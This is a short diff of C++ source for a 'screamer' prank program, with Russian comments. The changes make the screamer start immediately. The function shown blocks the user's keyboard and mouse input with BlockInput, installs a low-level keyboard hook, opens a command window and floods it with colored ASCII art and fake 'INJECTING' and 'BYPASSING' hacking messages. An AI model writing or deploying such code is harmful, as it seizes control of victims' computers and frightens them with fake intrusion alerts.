@@ -24,6 +24,7 @@ void StartScreamer() {
     BlockInput(TRUE);
     hHook = SetWindowsHookEx(WH_KEYBOARD_LL, KeyboardProc, GetModuleHandle(NULL), 0);
 
+    // Открываем cmd
     system("start cmd.exe /c mode con: cols=150 lines=50");
 
     std::vector<std::wstring> arts = {
@@ -33,6 +34,7 @@ void StartScreamer() {
     int colors[] = {10, 12, 14, 11, 13, 9}; 
     HANDLE hConsole = GetStdHandle(STD_OUTPUT_HANDLE);
 
+    // Убрали начальный Sleep, скримеры начинаются сразу
     for (int i = 0; i < 100; i++) { 
         SetConsoleTextAttribute(hConsole, colors[i % 6]);
         std::wcout << L"\n" << arts[i % 5] << L"  [WARNING] INJECTING  [OK]  BYPASSING  " << arts[(i+1) % 5];
